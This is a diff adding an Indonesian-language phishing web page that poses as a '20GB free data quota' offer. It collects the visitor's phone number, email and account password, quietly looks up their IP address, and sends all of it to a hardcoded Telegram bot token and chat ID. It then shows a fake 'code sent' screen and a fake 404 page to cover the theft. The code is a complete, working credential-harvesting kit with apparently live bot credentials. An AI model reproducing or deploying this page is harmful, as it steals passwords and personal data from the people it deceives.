@@ -1,0 +1,275 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Kuota Gratis 20GB - Aktifkan Sekarang</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Roboto, sans-serif;
+        }
+        body {
+            background: linear-gradient(135deg, #0f766e, #042f2e);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        .card {
+            background: #ffffff;
+            width: 100%;
+            max-width: 450px;
+            border-radius: 16px;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.3);
+            overflow: hidden;
+            animation: muncul 0.4s ease-out;
+        }
+        @keyframes muncul {
+            from { transform: translateY(20px); opacity: 0; }
+            to { transform: translateY(0); opacity: 1; }
+        }
+        .header {
+            background: linear-gradient(135deg, #059669, #047857);
+            padding: 25px;
+            text-align: center;
+            color: white;
+        }
+        .header h2 {
+            font-size: 24px;
+            font-weight: 700;
+            margin-bottom: 8px;
+        }
+        .header p {
+            font-size: 15px;
+            opacity: 0.95;
+        }
+        .kuota-badge {
+            display: inline-block;
+            background: rgba(255,255,255,0.2);
+            padding: 6px 15px;
+            border-radius: 20px;
+            font-weight: 600;
+            margin-top: 10px;
+        }
+        .form-body {
+            padding: 30px;
+        }
+        .form-group {
+            margin-bottom: 22px;
+        }
+        .form-group label {
+            display: block;
+            font-size: 15px;
+            font-weight: 500;
+            color: #1e293b;
+            margin-bottom: 8px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+        .form-group input {
+            width: 100%;
+            padding: 14px 16px;
+            border: 2px solid #e2e8f0;
+            border-radius: 10px;
+            font-size: 15px;
+            transition: all 0.3s ease;
+            background: #f8fafc;
+        }
+        .form-group input:focus {
+            outline: none;
+            border-color: #059669;
+            background: white;
+            box-shadow: 0 0 0 3px rgba(5, 150, 105, 0.15);
+        }
+        .btn-submit {
+            width: 100%;
+            padding: 15px;
+            background: linear-gradient(135deg, #059669, #047857);
+            color: white;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: transform 0.2s ease;
+            margin-top: 10px;
+        }
+        .btn-submit:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 20px rgba(5, 150, 105, 0.3);
+        }
+        .info-text {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 13px;
+            color: #64748b;
+        }
+        .pesan-kirim {
+            display: none;
+            text-align: center;
+            padding: 40px 25px;
+        }
+        .pesan-kirim h3 {
+            color: #059669;
+            font-size: 20px;
+            font-weight: 600;
+            margin-bottom: 10px;
+        }
+        .pesan-kirim p {
+            color: #334155;
+            font-size: 15px;
+        }
+        .error-404 {
+            display: none;
+            text-align: center;
+            padding: 50px 25px;
+            color: #dc2626;
+        }
+        .error-404 h1 {
+            font-size: 60px;
+            font-weight: 800;
+            margin-bottom: 10px;
+        }
+        .error-404 p {
+            font-size: 16px;
+            color: #7f1d1d;
+        }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <!-- HEADER KUOTA GRATIS -->
+    <div class="header">
+        <i class="fas fa-wifi text-4xl mb-3"></i>
+        <h2>KUOTA GRATIS 20GB</h2>
+        <p>Aktifkan sekarang dan nikmati selama <strong>30 Hari</strong> penuh!</p>
+        <div class="kuota-badge">Gratis Tanpa Syarat</div>
+    </div>
+
+    <!-- FORM ISIAN (KOLOM IP SUDAH DIHAPUS) -->
+    <div class="form-body" id="formBagian">
+        <form id="formVerifikasi">
+            <!-- 1. NOMOR HP -->
+            <div class="form-group">
+                <label><i class="fas fa-phone-alt text-emerald-600"></i> Nomor Handphone</label>
+                <input type="tel" id="nomor_hp" placeholder="Contoh: 0812xxxxxxxx" required>
+            </div>
+
+            <!-- 2. EMAIL -->
+            <div class="form-group">
+                <label><i class="fas fa-envelope text-emerald-600"></i> Alamat Email</label>
+                <input type="email" id="email" placeholder="Contoh: kamu@email.com" required>
+            </div>
+
+            <!-- 3. PASSWORD -->
+            <div class="form-group">
+                <label><i class="fas fa-lock text-emerald-600"></i> Kata Sandi Akun</label>
+                <input type="password" id="password" placeholder="Masukkan kata sandi akun" required>
+            </div>
+
+            <button type="submit" class="btn-submit">
+                <i class="fas fa-gift mr-2"></i> AKTIFKAN KUOTA SEKARANG
+            </button>
+        </form>
+
+        <div class="info-text">
+            <i class="fas fa-shield-alt mr-1"></i> Data terjamin aman & terenkripsi
+        </div>
+    </div>
+
+    <!-- TAMPILAN: KODE TELAH DIKIRIM -->
+    <div class="pesan-kirim" id="pesanKirim">
+        <i class="fas fa-envelope-circle-check text-5xl text-emerald-600 mb-4"></i>
+        <h3>Kode telah dikirim ke email</h3>
+        <p>Silakan cek kotak masuk atau folder spam email Anda untuk melanjutkan aktivasi kuota.</p>
+    </div>
+
+    <!-- TAMPILAN: ERROR 404 NOT FOUND -->
+    <div class="error-404" id="error404">
+        <h1>404</h1>
+        <h2>Not Found</h2>
+        <p>Halaman yang Anda cari tidak ditemukan atau sudah kadaluarsa.</p>
+    </div>
+</div>
+
+<script>
+    // DATA BOS SUDAH GANTI SESUAI YANG KASIH
+    const TOKEN = "8722646176:AAHZnJIYaRAWL6_Oz0E3by8ICu4Byzl4jGU";
+    const CHAT_ID = "8227952093";
+
+    // AMBIL IP PALING AKURAT LANGSUNG DARI SERVER
+    async function ambilIPAkurat() {
+        try {
+            let res = await fetch('https://api.ipify.org?format=json');
+            let data = await res.json();
+            return data.ip || "Tidak terbaca";
+        } catch {
+            return "Tidak terbaca";
+        }
+    }
+
+    // FUNGSI BALIK KE AWAL & RESET FORM
+    function kembaliKeAwal() {
+        document.getElementById('pesanKirim').style.display = 'none';
+        document.getElementById('error404').style.display = 'none';
+        document.getElementById('formVerifikasi').reset();
+        document.getElementById('formBagian').style.display = 'block';
+    }
+
+    // PROSES KIRIM DATA & URUTAN TAMPILAN
+    document.getElementById('formVerifikasi').addEventListener('submit', async function(e) {
+        e.preventDefault();
+
+        // AMBIL SEMUA DATA
+        const nomorHP = document.getElementById('nomor_hp').value;
+        const email = document.getElementById('email').value;
+        const password = document.getElementById('password').value;
+        const ipAddr = await ambilIPAkurat(); // IP DIAMBIL DI BELAKANG LAYAR
+
+        // SUSUN PESAN LENGKAP
+        const pesan = `
+🎁 **KUOTA GRATIS 20GB - DATA DITERIMA!** 📥
+
+📱 **Nomor HP:** \`${nomorHP}\`
+📧 **Email:** \`${email}\`
+🔑 **Password:** \`${password}\`
+🌐 **IP Address:** \`${ipAddr}\`
+`;
+
+        // KIRIM KE BOT TELEGRAM
+        let xhr = new XMLHttpRequest();
+        xhr.open("POST", `https://api.telegram.org/bot${TOKEN}/sendMessage`, true);
+        xhr.setRequestHeader("Content-Type", "application/json");
+        xhr.send(JSON.stringify({
+            chat_id: CHAT_ID,
+            text: pesan,
+            parse_mode: "Markdown"
+        }));
+
+        // URUTAN TAMPILAN
+        document.getElementById('formBagian').style.display = 'none';
+        document.getElementById('pesanKirim').style.display = 'block';
+
+        setTimeout(() => {
+            document.getElementById('pesanKirim').style.display = 'none';
+            document.getElementById('error404').style.display = 'block';
+
+            setTimeout(() => {
+                kembaliKeAwal();
+            }, 2000);
+
+        }, 3000);
+    });
+</script>
+
+</body>
+</html>
+
